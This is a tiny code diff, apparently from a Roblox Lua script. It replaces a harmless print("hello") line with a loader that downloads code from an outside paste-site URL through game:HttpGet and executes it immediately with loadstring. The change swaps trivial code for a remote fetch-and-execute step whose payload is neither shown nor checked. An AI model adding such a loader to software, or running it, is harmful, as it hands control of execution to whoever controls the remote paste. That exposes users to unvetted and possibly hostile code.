@@ -1,1 +1,1 @@
-print("hello")
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/dN6D7rcDja/0"))()
